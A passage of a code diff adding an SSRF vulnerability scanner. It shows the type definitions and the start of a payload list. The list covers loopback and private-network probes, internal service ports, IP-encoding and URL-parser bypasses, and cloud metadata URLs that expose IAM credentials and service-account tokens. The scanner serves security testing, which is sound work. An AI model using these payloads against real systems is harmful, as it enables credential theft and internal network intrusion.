@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Server-Side Request Forgery (SSRF) Vulnerability Scanner
+     3→ * PRODUCTION-READY Implementation with Real HTTP Testing
+     4→ * 
+     5→ * Features:
+     6→ * - Real HTTP requests to target endpoints with SSRF payloads
+     7→ * - Timing-based blind SSRF detection with baseline comparison
+     8→ * - Response content analysis for cloud metadata, internal services
+     9→ * - Internal IP/hostname testing (localhost, 127.0.0.1, 10.x, 172.16-31.x, 192.168.x)
+    10→ * - Cloud metadata endpoint testing (AWS 169.254.169.254, GCP, Azure)
+    11→ * - URL encoding and bypass technique testing
+    12→ * - Redirect-based SSRF detection
+    13→ * - Protocol smuggling attempts (file://, gopher://, dict://)
+    14→ * - DNS rebinding indicators
+    15→ */
+    16→
+    17→import { serve } from 'bun';
+    18→
+    19→// ============================================================================
+    20→// Types and Interfaces
+    21→// ============================================================================
+    22→
+    23→interface ScanRequest {
+    24→  target: string;
+    25→  method?: 'GET' | 'POST';
+    26→  headers?: Record<string, string>;
+    27→  body?: string | Record<string, unknown>;
+    28→  params?: Record<string, string>;
+    29→  scanTypes?: string[];
+    30→  timeout?: number;
+    31→  callbackUrl?: string;
+    32→  oobCallbackUrl?: string;
+    33→  // New options for production scanning
+    34→  delayThreshold?: number;      // ms threshold for timing attacks
+    35→  maxConcurrent?: number;       // concurrent request limit
+    36→  followRedirects?: boolean;    // follow redirects during test
+    37→}
+    38→
+    39→interface SsrfTestPayload {
+    40→  id: string;
+    41→  payload: string;
+    42→  category: string;
+    43→  subcategory: string;
+    44→  targetHost: string;
+    45→  targetPort?: number;
+    46→  description: string;
+    47→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    48→  bypassTechnique: string;
+    49→  expectedBehavior: string;
+    50→  // Production fields
+    51→  isBlind: boolean;             // Requires timing analysis
+    52→  expectedDelayMs?: number;     // Expected delay for blind detection
+    53→  contentIndicators?: RegExp[];  // Patterns to detect in response
+    54→}
+    55→
+    56→interface SSRFTestResult {
+    57→  payloadId: string;
+    58→  payload: string;
+    59→  url: string;
+    60→  statusCode: number;
+    61→  responseTimeMs: number;
+    62→  bodyLength: number;
+    63→  bodySnippet: string;
+    64→  headers: Record<string, string>;
+    65→  redirectUrl?: string;
+    66→  error?: string;
+    67→  // Detection results
+    68→  isVulnerable: boolean;
+    69→  confidence: number;
+    70→  evidence: string;
+    71→  detectionMethod: 'content' | 'timing' | 'status' | 'redirect' | 'error-message';
+    72→}
+    73→
+    74→interface Vulnerability {
+    75→  id: string;
+    76→  type: string;
+    77→  subtype: string;
+    78→  parameter: string;
+    79→  payload: string;
+    80→  evidence: string;
+    81→  confidence: number;
+    82→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    83→  targetAccessed?: string;
+    84→  remediation: string;
+    85→  requestUrl: string;
+    86→  responseSnippet: string;
+    87→  responseTimeMs: number;
+    88→  detectionMethod: string;
+    89→  timestamp: string;
+    90→}
+    91→
+    92→interface ScanResult {
+    93→  success: boolean;
+    94→  target: string;
+    95→  timestamp: string;
+    96→  duration: number;
+    97→  vulnerabilities: Vulnerability[];
+    98→  summary: {
+    99→    totalVulns: number;
+   100→    critical: number;
+   101→    high: number;
+   102→    medium: number;
+   103→    low: number;
+   104→    info: number;
+   105→  };
+   106→  scannedParameters: number;
+   107→  testedPayloads: number;
+   108→  baselineResponseTime: number;
+   109→  testResults: SSRFTestResult[];
+   110→  error?: string;
+   111→}
+   112→
+   113→interface BaselineResult {
+   114→  statusCode: number;
+   115→  responseTimeMs: number;
+   116→  bodyLength: number;
+   117→  bodyHash: string; // Simple hash for comparison
+   118→  headers: Record<string, string>;
+   119→}
+   120→
+   121→// ============================================================================
+   122→// Production SSRF Payload Database
+   123→// ============================================================================
+   124→
+   125→const SSRF_PAYLOADS: SsrfTestPayload[] = [
+   126→  // ==========================================================================
+   127→  // LOCALHOST / LOOPBACK ATTACKS - Critical Severity
+   128→  // ==========================================================================
+   129→  {
+   130→    id: 'ssrf-local-001',
+   131→    payload: 'http://127.0.0.1',
+   132→    category: 'localhost',
+   133→    subcategory: 'ipv4-loopback',
+   134→    targetHost: '127.0.0.1',
+   135→    description: 'Localhost IPv4 direct access',
+   136→    severity: 'critical',
+   137→    bypassTechnique: 'direct-ip',
+   138→    expectedBehavior: 'Server makes request to localhost',
+   139→    isBlind: false,
+   140→    contentIndicators: [/localhost/i, /127\.0\.0\.1/i, /root/i, /admin/i]
+   141→  },
+   142→  {
+   143→    id: 'ssrf-local-002',
+   144→    payload: 'http://127.0.0.1:80',
+   145→    category: 'localhost',
+   146→    subcategory: 'ipv4-loopback-port',
+   147→    targetHost: '127.0.0.1',
+   148→    targetPort: 80,
+   149→    description: 'Localhost IPv4 with explicit port',
+   150→    severity: 'critical',
+   151→    bypassTechnique: 'direct-ip-port',
+   152→    expectedBehavior: 'Server makes request to localhost:80',
+   153→    isBlind: false,
+   154→    contentIndicators: [/localhost/i, /127\.0\.0\.1/i]
+   155→  },
+   156→  {
+   157→    id: 'ssrf-local-003',
+   158→    payload: 'http://127.0.0.1:22',
+   159→    category: 'localhost',
+   160→    subcategory: 'ipv4-ssh-port',
+   161→    targetHost: '127.0.0.1',
+   162→    targetPort: 22,
+   163→    description: 'SSH service port probe',
+   164→    severity: 'high',
+   165→    bypassTechnique: 'port-scan',
+   166→    expectedBehavior: 'SSH banner or connection refused',
+   167→    isBlind: true,
+   168→    expectedDelayMs: 3000,
+   169→    contentIndicators: [/SSH/i, /OpenSSH/i, /Protocol mismatch/i]
+   170→  },
+   171→  {
+   172→    id: 'ssrf-local-004',
+   173→    payload: 'http://[::1]',
+   174→    category: 'localhost',
+   175→    subcategory: 'ipv6-loopback',
+   176→    targetHost: '::1',
+   177→    description: 'IPv6 loopback address',
+   178→    severity: 'critical',
+   179→    bypassTechnique: 'ipv6',
+   180→    expectedBehavior: 'Server makes request to IPv6 localhost',
+   181→    isBlind: false,
+   182→    contentIndicators: [/localhost/i, /\[::1\]/i]
+   183→  },
+   184→  {
+   185→    id: 'ssrf-local-005',
+   186→    payload: 'http://[::]:80/',
+   187→    category: 'localhost',
+   188→    subcategory: 'ipv6-unspecified',
+   189→    targetHost: '::',
+   190→    targetPort: 80,
+   191→    description: 'IPv6 unspecified address (all interfaces)',
+   192→    severity: 'critical',
+   193→    bypassTechnique: 'ipv6-wildcard',
+   194→    expectedBehavior: 'Binds to all interfaces',
+   195→    isBlind: false
+   196→  },
+   197→  {
+   198→    id: 'ssrf-local-006',
+   199→    payload: 'http://0.0.0.0',
+   200→    category: 'localhost',
+   201→    subcategory: 'ipv4-unspecified',
+   202→    targetHost: '0.0.0.0',
+   203→    description: 'IPv4 unspecified address',
+   204→    severity: 'high',
+   205→    bypassTechnique: 'ipv4-wildcard',
+   206→    expectedBehavior: 'Resolves to localhost on many systems',
+   207→    isBlind: false
+   208→  },
+   209→  {
+   210→    id: 'ssrf-local-007',
+   211→    payload: 'http://localhost',
+   212→    category: 'localhost',
+   213→    subcategory: 'hostname',
+   214→    targetHost: 'localhost',
+   215→    description: 'Hostname localhost resolution',
+   216→    severity: 'high',
+   217→    bypassTechnique: 'hostname',
+   218→    expectedBehavior: 'DNS resolution to 127.0.0.1',
+   219→    isBlind: false,
+   220→    contentIndicators: [/localhost/i, /127\.0\.0\.1/i]
+   221→  },
+   222→  {
+   223→    id: 'ssrf-local-008',
+   224→    payload: 'http://localhost:8080',
+   225→    category: 'localhost',
+   226→    subcategory: 'hostname-port',
+   227→    targetHost: 'localhost',
+   228→    targetPort: 8080,
+   229→    description: 'Localhost with common dev port',
+   230→    severity: 'high',
+   231→    bypassTechnique: 'hostname-port',
+   232→    expectedBehavior: 'Probe local development server',
+   233→    isBlind: true,
+   234→    expectedDelayMs: 2000
+   235→  },
+   236→  {
+   237→    id: 'ssrf-local-009',
+   238→    payload: 'http://127.0.1.1',
+   239→    category: 'localhost',
+   240→    subcategory: 'ipv4-variation',
+   241→    targetHost: '127.0.1.1',
+   242→    description: 'Loopback variation (Ubuntu default)',
+   243→    severity: 'high',
+   244→    bypassTechnique: 'ip-variation',
+   245→    expectedBehavior: 'Some systems resolve to loopback',
+   246→    isBlind: false
+   247→  },
+   248→  {
+   249→    id: 'ssrf-local-010',
+   250→    payload: 'http://127.1',
+   251→    category: 'localhost',
+   252→    subcategory: 'ipv4-shorthand',
+   253→    targetHost: '127.1',
+   254→    description: 'Shorthand notation for 127.0.0.1',
+   255→    severity: 'medium',
+   256→    bypassTechnique: 'ip-shorthand',
+   257→    expectedBehavior: 'Some parsers accept shorthand',
+   258→    isBlind: false
+   259→  },
+   260→
+   261→  // ==========================================================================
+   262→  // IP ADDRESS ENCODING BYPASSES
+   263→  // ==========================================================================
+   264→  {
+   265→    id: 'ssrf-enc-001',
+   266→    payload: 'http://0x7f000001',
+   267→    category: 'bypass',
+   268→    subcategory: 'hex-encoding',
+   269→    targetHost: '127.0.0.1',
+   270→    description: 'Hexadecimal IP encoding (127.0.0.1)',
+   271→    severity: 'critical',
+   272→    bypassTechnique: 'hex-encoding',
+   273→    expectedBehavior: 'Bypasses IP regex filters',
+   274→    isBlind: false,
+   275→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+   276→  },
+   277→  {
+   278→    id: 'ssrf-enc-002',
+   279→    payload: 'http://0x7f.0.0.1',
+   280→    category: 'bypass',
+   281→    subcategory: 'mixed-hex',
+   282→    targetHost: '127.0.0.1',
+   283→    description: 'Mixed hex/decimal octet encoding',
+   284→    severity: 'high',
+   285→    bypassTechnique: 'mixed-encoding',
+   286→    expectedBehavior: 'Partial hex bypasses some filters',
+   287→    isBlind: false
+   288→  },
+   289→  {
+   290→    id: 'ssrf-enc-003',
+   291→    payload: 'http://2130706433',
+   292→    category: 'bypass',
+   293→    subcategory: 'decimal-ip',
+   294→    targetHost: '127.0.0.1',
+   295→    description: 'Decimal IP representation (127.0.0.1)',
+   296→    severity: 'critical',
+   297→    bypassTechnique: 'decimal-encoding',
+   298→    expectedBehavior: 'Integer IP accepted by some parsers',
+   299→    isBlind: false,
+   300→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+   301→  },
+   302→  {
+   303→    id: 'ssrf-enc-004',
+   304→    payload: 'http://017700000001',
+   305→    category: 'bypass',
+   306→    subcategory: 'octal-encoding',
+   307→    targetHost: '127.0.0.1',
+   308→    description: 'Octal IP encoding',
+   309→    severity: 'high',
+   310→    bypassTechnique: 'octal-encoding',
+   311→    expectedBehavior: 'Octal bypasses decimal-only checks',
+   312→    isBlind: false
+   313→  },
+   314→  {
+   315→    id: 'ssrf-enc-005',
+   316→    payload: 'http://0x7f000001:80',
+   317→    category: 'bypass',
+   318→    subcategory: 'hex-with-port',
+   319→    targetHost: '127.0.0.1',
+   320→    targetPort: 80,
+   321→    description: 'Hex IP with port specification',
+   322→    severity: 'critical',
+   323→    bypassTechnique: 'hex-port',
+   324→    expectedBehavior: 'Hex encoding with port bypass',
+   325→    isBlind: false
+   326→  },
+   327→  {
+   328→    id: 'ssrf-enc-006',
+   329→    payload: 'http://%30%37%37%2E%30%2E%30%2E%30%31',
+   330→    category: 'bypass',
+   331→    subcategory: 'url-encode-octets',
+   332→    targetHost: '127.0.0.1',
+   333→    description: 'URL-encoded octet digits',
+   334→    severity: 'high',
+   335→    bypassTechnique: 'url-encoding',
+   336→    expectedBehavior: 'Double decoding bypass',
+   337→    isBlind: false
+   338→  },
+   339→
+   340→  // ==========================================================================
+   341→  // CLOUD METADATA ENDPOINTS - Critical (Real Cloud Credential Exposure)
+   342→  // ==========================================================================
+   343→  {
+   344→    id: 'ssrf-cloud-001',
+   345→    payload: 'http://169.254.169.254/latest/meta-data/',
+   346→    category: 'cloud-metadata',
+   347→    subcategory: 'aws-metadata',
+   348→    targetHost: '169.254.169.254',
+   349→    description: 'AWS EC2 metadata endpoint (root)',
+   350→    severity: 'critical',
+   351→    bypassTechnique: 'cloud-linklocal',
+   352→    expectedBehavior: 'Expose AWS instance metadata',
+   353→    isBlind: false,
+   354→    contentIndicators: [
+   355→      /ami-id/i, /instance-id/i, /hostname/i, /public-keys/i,
+   356→      /security-groups/i, /reservation-id/i, /ami-launch-index/i,
+   357→      /"code"/i, /"lastUpdated"/i, /"region"/i, /"accountId"/i,
+   358→      /ami-[a-f0-9]+/i, /i-[a-f0-9]{8,}/i
+   359→    ]
+   360→  },
+   361→  {
+   362→    id: 'ssrf-cloud-002',
+   363→    payload: 'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+   364→    category: 'cloud-metadata',
+   365→    subcategory: 'aws-iam-roles',
+   366→    targetHost: '169.254.169.254',
+   367→    description: 'AWS IAM security credentials listing',
+   368→    severity: 'critical',
+   369→    bypassTechnique: 'cloud-linklocal',
+   370→    expectedBehavior: 'List IAM roles attached to instance',
+   371→    isBlind: false,
+   372→    contentIndicators: [/[A-Z][A-Za-z0-9_-]+/, /"Code"/i, /"LastUpdated"/i, /"Type"/i, /"AccessKeyId"/i]
+   373→  },
+   374→  {
+   375→    id: 'ssrf-cloud-003',
+   376→    payload: 'http://169.254.169.254/latest/user-data/',
+   377→    category: 'cloud-metadata',
+   378→    subcategory: 'aws-userdata',
+   379→    targetHost: '169.254.169.254',
+   380→    description: 'AWS EC2 user-data endpoint',
+   381→    severity: 'critical',
+   382→    bypassTechnique: 'cloud-linklocal',
+   383→    expectedBehavior: 'Expose user-data (often contains secrets)',
+   384→    isBlind: false,
+   385→    contentIndicators: [/#cloud-config/i, /password/i, /secret/i, /key/i, /token/i, /-----BEGIN/i]
+   386→  },
+   387→  {
+   388→    id: 'ssrf-cloud-004',
+   389→    payload: 'http://169.254.169.254/latest/dynamic/instance-identity/document',
+   390→    category: 'cloud-metadata',
+   391→    subcategory: 'aws-identity-doc',
+   392→    targetHost: '169.254.169.254',
+   393→    description: 'AWS instance identity document',
+   394→    severity: 'high',
+   395→    bypassTechnique: 'cloud-linklocal',
+   396→    expectedBehavior: 'Full instance identity exposure',
+   397→    isBlind: false,
+   398→    contentIndicators: [/"accountId"/i, /"instanceId"/i, /"region"/i, /"availabilityZone"/i]
+   399→  },
+   400→  {
+   401→    id: 'ssrf-cloud-005',
+   402→    payload: 'http://metadata.google.internal/computeMetadata/v1/',
+   403→    category: 'cloud-metadata',
+   404→    subcategory: 'gcp-metadata-root',
+   405→    targetHost: 'metadata.google.internal',
+   406→    description: 'GCP metadata root endpoint',
+   407→    severity: 'critical',
+   408→    bypassTechnique: 'cloud-hostname',
+   409→    expectedBehavior: 'Expose GCP instance metadata',
+   410→    isBlind: false,
+   411→    contentIndicators: [/project/, /instance/, /service-accounts/, /snapshot/, /disk/]
+   412→  },
+   413→  {
+   414→    id: 'ssrf-cloud-006',
+   415→    payload: 'http://metadata.google.internal/computeMetadata/v1/project/attributes/',
+   416→    category: 'cloud-metadata',
+   417→    subcategory: 'gcp-project-attrs',
+   418→    targetHost: 'metadata.google.internal',
+   419→    description: 'GCP project attributes (may contain secrets)',
+   420→    severity: 'critical',
+   421→    bypassTechnique: 'cloud-hostname',
+   422→    expectedBehavior: 'Project-level attributes exposure',
+   423→    isBlind: false,
+   424→    contentIndicators: [/ssh-keys/i, /startup-script/i, /project-id/i]
+   425→  },
+   426→  {
+   427→    id: 'ssrf-cloud-007',
+   428→    payload: 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token',
+   429→    category: 'cloud-metadata',
+   430→    subcategory: 'gcp-service-account-token',
+   431→    targetHost: 'metadata.google.internal',
+   432→    description: 'GCP default service account token',
+   433→    severity: 'critical',
+   434→    bypassTechnique: 'cloud-hostname',
+   435→    expectedBehavior: 'OAuth2 token exposure',
+   436→    isBlind: false,
+   437→    contentIndicators: [/"access_token"/i, /"expires_in"/i, /"token_type"/i, /ya29\.[a-zA-Z0-9_-]+/i]
+   438→  },
+   439→  {
+   440→    id: 'ssrf-cloud-008',
+   441→    payload: 'http://169.254.169.254/metadata/instance?api-version=2017-08-01',
+   442→    category: 'cloud-metadata',
+   443→    subcategory: 'azure-metadata',
+   444→    targetHost: '169.254.169.254',
+   445→    description: 'Azure Instance Metadata Service (IMDS)',
+   446→    severity: 'critical',
+   447→    bypassTechnique: 'cloud-linklocal',
+   448→    expectedBehavior: 'Azure VM metadata exposure',
+   449→    isBlind: false,
+   450→    contentIndicators: [/"name"/i, /"location"/i, /"subscriptionId"/i, /"resourceGroupName"/i, /"vmId"/i]
+   451→  },
+   452→  {
+   453→    id: 'ssrf-cloud-009',
+   454→    payload: 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/',
+   455→    category: 'cloud-metadata',
+   456→    subcategory: 'azure-managed-identity',
+   457→    targetHost: '169.254.169.254',
+   458→    description: 'Azure managed identity OAuth token',
+   459→    severity: 'critical',
+   460→    bypassTechnique: 'cloud-linklocal',
+   461→    expectedBehavior: 'Managed identity token exposure',
+   462→    isBlind: false,
+   463→    contentIndicators: [/"access_token"/i, /"expires_on"/i, /"resource"/i, /eyJ[a-zA-Z0-9_-]+/i]
+   464→  },
+   465→  {
+   466→    id: 'ssrf-cloud-010',
+   467→    payload: 'http://100.100.100.200/latest/meta-data/',
+   468→    category: 'cloud-metadata',
+   469→    subcategory: 'alibaba-metadata',
+   470→    targetHost: '100.100.100.200',
+   471→    description: 'Alibaba Cloud metadata endpoint',
+   472→    severity: 'high',
+   473→    bypassTechnique: 'cloud-linklocal',
+   474→    expectedBehavior: 'Alibaba ECS metadata exposure',
+   475→    isBlind: false,
+   476→    contentIndicators: [/instance-id/i, /image-id/i, /zone-id/i, /owner-id/i]
+   477→  },
+   478→
+   479→  // ==========================================================================
+   480→  // PRIVATE NETWORK SCANNING - RFC1918 Addresses
+   481→  // ==========================================================================
+   482→  {
+   483→    id: 'ssrf-private-001',
+   484→    payload: 'http://10.0.0.1',
+   485→    category: 'private-network',
+   486→    subcategory: 'class-a',
+   487→    targetHost: '10.0.0.1',
+   488→    description: 'RFC1918 Class A private network',
+   489→    severity: 'high',
+   490→    bypassTechnique: 'private-ip',
+   491→    expectedBehavior: 'Internal network access',
+   492→    isBlind: true,
+   493→    expectedDelayMs: 2000
+   494→  },
+   495→  {
+   496→    id: 'ssrf-private-002',
+   497→    payload: 'http://10.0.0.1:8080',
+   498→    category: 'private-network',
+   499→    subcategory: 'class-a-port',
+   500→    targetHost: '10.0.0.1',
+   501→    targetPort: 8080,
+   502→    description: 'Class A with common service port',
+   503→    severity: 'high',
+   504→    bypassTechnique: 'private-ip-port',
+   505→    expectedBehavior: 'Internal web service probe',
+   506→    isBlind: true,
+   507→    expectedDelayMs: 3000
+   508→  },
+   509→  {
+   510→    id: 'ssrf-private-003',
+   511→    payload: 'http://172.16.0.1',
+   512→    category: 'private-network',
+   513→    subcategory: 'class-b',
+   514→    targetHost: '172.16.0.1',
+   515→    description: 'RFC1918 Class B private network',
+   516→    severity: 'high',
+   517→    bypassTechnique: 'private-ip',
+   518→    expectedBehavior: 'Internal network access',
+   519→    isBlind: true,
+   520→    expectedDelayMs: 2000
+   521→  },
+   522→  {
+   523→    id: 'ssrf-private-004',
+   524→    payload: 'http://172.16.0.1:3306',
+   525→    category: 'private-network',
+   526→    subcategory: 'class-b-mysql',
+   527→    targetHost: '172.16.0.1',
+   528→    targetPort: 3306,
+   529→    description: 'Class B MySQL port probe',
+   530→    severity: 'high',
+   531→    bypassTechnique: 'port-scan',
+   532→    expectedBehavior: 'Database service fingerprinting',
+   533→    isBlind: true,
+   534→    expectedDelayMs: 3000,
+   535→    contentIndicators: [/mysql/i, /5\.\d+\.\d+/, /protocol.*10/i]
+   536→  },
+   537→  {
+   538→    id: 'ssrf-private-005',
+   539→    payload: 'http://192.168.0.1',
+   540→    category: 'private-network',
+   541→    subcategory: 'class-c',
+   542→    targetHost: '192.168.0.1',
+   543→    description: 'RFC1918 Class C private network',
+   544→    severity: 'high',
+   545→    bypassTechnique: 'private-ip',
+   546→    expectedBehavior: 'Internal network access (common gateway)',
+   547→    isBlind: true,
+   548→    expectedDelayMs: 2000
+   549→  },
+   550→  {
+   551→    id: 'ssrf-private-006',
+   552→    payload: 'http://192.168.1.1',
+   553→    category: 'private-network',
+   554→    subcategory: 'router-gateway',
+   555→    targetHost: '192.168.1.1',
+   556→    description: 'Common router/gateway address',
+   557→    severity: 'high',
+   558→    bypassTechnique: 'private-ip',
+   559→    expectedBehavior: 'Router admin panel access',
+   560→    isBlind: false,
+   561→    contentIndicators: [/router/i, /admin/i, /login/i, /password/i, /wan/i, /lan/i]
+   562→  },
+   563→  {
+   564→    id: 'ssrf-private-007',
+   565→    payload: 'http://192.168.1.1:8080',
+   566→    category: 'private-network',
+   567→    subcategory: 'router-alt-port',
+   568→    targetHost: '192.168.1.1',
+   569→    targetPort: 8080,
+   570→    description: 'Router alternative admin port',
+   571→    severity: 'medium',
+   572→    bypassTechnique: 'port-scan',
+   573→    expectedBehavior: 'Alternative router interface',
+   574→    isBlind: true,
+   575→    expectedDelayMs: 2500
+   576→  },
+   577→
+   578→  // ==========================================================================
+   579→  // COMMON INTERNAL SERVICE PORTS
+   580→  // ==========================================================================
+   581→  {
+   582→    id: 'ssrf-port-001',
+   583→    payload: 'http://127.0.0.1:6379',
+   584→    category: 'internal-services',
+   585→    subcategory: 'redis',
+   586→    targetHost: '127.0.0.1',
+   587→    targetPort: 6379,
+   588→    description: 'Redis database server',
+   589→    severity: 'critical',
+   590→    bypassTechnique: 'port-scan',
+   591→    expectedBehavior: 'Redis service info disclosure',
+   592→    isBlind: false,
+   593→    contentIndicators: [/redis_version/i, /# Server/i, /redis_bits/i, /NOAUTH/i]
+   594→  },
+   595→  {
+   596→    id: 'ssrf-port-002',
+   597→    payload: 'http://127.0.0.1:3306',
+   598→    category: 'internal-services',
+   599→    subcategory: 'mysql',
+   600→    targetHost: '127.0.0.1',
+   601→    targetPort: 3306,
+   602→    description: 'MySQL/MariaDB database',
+   603→    severity: 'critical',
+   604→    bypassTechnique: 'port-scan',
+   605→    expectedBehavior: 'Database protocol handshake',
+   606→    isBlind: false,
+   607→    contentIndicators: [/mysql/i, /5\.\d+\.\d+/, /8\.\d+\.\d+/, /host .*is not allowed/i]
+   608→  },
+   609→  {
+   610→    id: 'ssrf-port-003',
+   611→    payload: 'http://127.0.0.1:5432',
+   612→    category: 'internal-services',
+   613→    subcategory: 'postgresql',
+   614→    targetHost: '127.0.0.1',
+   615→    targetPort: 5432,
+   616→    description: 'PostgreSQL database',
+   617→    severity: 'critical',
+   618→    bypassTechnique: 'port-scan',
+   619→    expectedBehavior: 'PostgreSQL protocol response',
+   620→    isBlind: false,
+   621→    contentIndicators: [/postgresql/i, /3\.0/i, /authentication/i, /md5/i]
+   622→  },
+   623→  {
+   624→    id: 'ssrf-port-004',
+   625→    payload: 'http://127.0.0.1:27017',
+   626→    category: 'internal-services',
+   627→    subcategory: 'mongodb',
+   628→    targetHost: '127.0.0.1',
+   629→    targetPort: 27017,
+   630→    description: 'MongoDB database',
+   631→    severity: 'critical',
+   632→    bypassTechnique: 'port-scan',
+   633→    expectedBehavior: 'MongoDB wire protocol',
+   634→    isBlind: true,
+   635→    expectedDelayMs: 2000
+   636→  },
+   637→  {
+   638→    id: 'ssrf-port-005',
+   639→    payload: 'http://127.0.0.1:9200',
+   640→    category: 'internal-services',
+   641→    subcategory: 'elasticsearch',
+   642→    targetHost: '127.0.0.1',
+   643→    targetPort: 9200,
+   644→    description: 'Elasticsearch REST API',
+   645→    severity: 'high',
+   646→    bypassTechnique: 'port-scan',
+   647→    expectedBehavior: 'Elasticsearch cluster info',
+   648→    isBlind: false,
+   649→    contentIndicators: [/cluster_name/i, /"name"/i, /"version"/i, /"status"/i, /elasticsearch/i]
+   650→  },
+   651→  {
+   652→    id: 'ssrf-port-006',
+   653→    payload: 'http://127.0.0.1:9090',
+   654→    category: 'internal-services',
+   655→    subcategory: 'prometheus',
+   656→    targetHost: '127.0.0.1',
+   657→    targetPort: 9090,
+   658→    description: 'Prometheus monitoring',
+   659→    severity: 'high',
+   660→    bypassTechnique: 'port-scan',
+   661→    expectedBehavior: 'Metrics dashboard access',
+   662→    isBlind: false,
+   663→    contentIndicators: [/prometheus/i, /metrics/i, /targets/i, /alerts/i, /graph/i]
+   664→  },
+   665→  {
+   666→    id: 'ssrf-port-007',
+   667→    payload: 'http://127.0.0.1:11211',
+   668→    category: 'internal-services',
+   669→    subcategory: 'memcached',
+   670→    targetHost: '127.0.0.1',
+   671→    targetPort: 11211,
+   672→    description: 'Memcached cache server',
+   673→    severity: 'high',
+   674→    bypassTechnique: 'port-scan',
+   675→    expectedBehavior: 'Cache stats exposure',
+   676→    isBlind: true,
+   677→    expectedDelayMs: 2000
+   678→  },
+   679→  {
+   680→    id: 'ssrf-port-008',
+   681→    payload: 'http://127.0.0.1:5672',
+   682→    category: 'internal-services',
+   683→    subcategory: 'rabbitmq',
+   684→    targetHost: '127.0.0.1',
+   685→    targetPort: 5672,
+   686→    description: 'RabbitMQ message broker',
+   687→    severity: 'medium',
+   688→    bypassTechnique: 'port-scan',
+   689→    expectedBehavior: 'AMQP protocol handshake',
+   690→    isBlind: true,
+   691→    expectedDelayMs: 2000
+   692→  },
+   693→  {
+   694→    id: 'ssrf-port-009',
+   695→    payload: 'http://127.0.0.1:8500',
+   696→    category: 'internal-services',
+   697→    subcategory: 'consul',
+   698→    targetHost: '127.0.0.1',
+   699→    targetPort: 8500,
+   700→    description: 'Consul service discovery',
+   701→    severity: 'high',
+   702→    bypassTechnique: 'port-scan',
+   703→    expectedBehavior: 'Service catalog exposure',
+   704→    isBlind: false,
+   705→    contentIndicators: [/consul/i, /services/i, /nodes/i, /health/i]
+   706→  },
+   707→  {
+   708→    id: 'ssrf-port-010',
+   709→    payload: 'http://127.0.0.1:2379',
+   710→    category: 'internal-services',
+   711→    subcategory: 'etcd',
+   712→    targetHost: '127.0.0.1',
+   713→    targetPort: 2379,
+   714→    description: 'etcd key-value store',
+   715→    severity: 'high',
+   716→    bypassTechnique: 'port-scan',
+   717→    expectedBehavior: 'Kubernetes/Docker config exposure',
+   718→    isBlind: false,
+   719→    contentIndicators: [/etcdserver/i, /cluster/i, /members/i, /version/i]
+   720→  },
+   721→  {
+   722→    id: 'ssrf-port-011',
+   723→    payload: 'http://127.0.0.1:4873',
+   724→    category: 'internal-services',
+   725→    subcategory: 'verdaccio',
+   726→    targetHost: '127.0.0.1',
+   727→    targetPort: 4873,
+   728→    description: 'Verdaccio npm registry',
+   729→    severity: 'medium',
+   730→    bypassTechnique: 'port-scan',
+   731→    expectedBehavior: 'Private npm registry access',
+   732→    isBlind: false,
+   733→    contentIndicators: [/verdaccio/i, /npm/i, /registry/i, /package/i]
+   734→  },
+   735→  {
+   736→    id: 'ssrf-port-012',
+   737→    payload: 'http://127.0.0.1:8081',
+   738→    category: 'internal-services',
+   739→    subcategory: 'nexus',
+   740→    targetHost: '127.0.0.1',
+   741→    targetPort: 8081,
+   742→    description: 'Nexus Repository Manager',
+   743→    severity: 'medium',
+   744→    bypassTechnique: 'port-scan',
+   745→    expectedBehavior: 'Artifact repository access',
+   746→    isBlind: false,
+   747→    contentIndicators: [/nexus/i, /repository/i, /maven/i, /npm/i]
+   748→  },
+   749→
+   750→  // ==========================================================================
+   751→  // URL PARSING BYPASS TECHNIQUES
+   752→  // ==========================================================================
+   753→  {
+   754→    id: 'ssrf-bypass-001',
+   755→    payload: 'http://evil.com@127.0.0.1',
+   756→    category: 'bypass',
+   757→    subcategory: 'auth-bypass',
+   758→    targetHost: '127.0.0.1',
+   759→    description: 'Auth section URL bypass (@ symbol)',
+   760→    severity: 'critical',
+   761→    bypassTechnique: 'auth-injection',
+   762→    expectedBehavior: 'Parser uses host after @',
+   763→    isBlind: false,
+   764→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+   765→  },
+   766→  {
+   767→    id: 'ssrf-bypass-002',
+   768→    payload: 'http://evil.com#@127.0.0.1',
+   769→    category: 'bypass',
+   770→    subcategory: 'fragment-bypass',
+   771→    targetHost: '127.0.0.1',
+   772→    description: 'Fragment bypass (#@ trick)',
+   773→    severity: 'high',
+   774→    bypassTechnique: 'fragment-injection',
+   775→    expectedBehavior: 'Fragment ignored by some parsers',
+   776→    isBlind: false
+   777→  },
+   778→  {
+   779→    id: 'ssrf-bypass-003',
+   780→    payload: 'http://127.0.0.1%23.evil.com',
+   781→    category: 'bypass',
+   782→    subcategory: 'fragment-trick',
+   783→    targetHost: '127.0.0.1',
+   784→    description: 'Encoded fragment before domain',
+   785→    severity: 'high',
+   786→    bypassTechnique: 'url-encoding',
+   787→    expectedBehavior: '%23 decoded to # after validation',
+   788→    isBlind: false
+   789→  },
+   790→  {
+   791→    id: 'ssrf-bypass-004',
+   792→    payload: 'http://127.0.0.1%00.evil.com',
+   793→    category: 'bypass',
+   794→    subcategory: 'null-byte',
+   795→    targetHost: '127.0.0.1',
+   796→    description: 'Null byte injection',
+   797→    severity: 'critical',
+   798→    bypassTechnique: 'null-byte',
+   799→    expectedBehavior: 'String termination at null byte',
+   800→    isBlind: false,
+   801→    contentIndicators: [/127\.0\.0\.1/i]
+   802→  },
+   803→  {
+   804→    id: 'ssrf-bypass-005',
+   805→    payload: 'http://127.0.0.1:.evil.com',
+   806→    category: 'bypass',
+   807→    subcategory: 'port-confusion',
+   808→    targetHost: '127.0.0.1',
+   809→    description: 'Port confusion with dot',
+   810→    severity: 'medium',
+   811→    bypassTechnique: 'port-obfuscation',
+   812→    expectedBehavior: 'Parser misinterprets port',
+   813→    isBlind: false
+   814→  },
+   815→  {
+   816→    id: 'ssrf-bypass-006',
+   817→    payload: 'http://127.0.0.1:/evil.com',
+   818→    category: 'bypass',
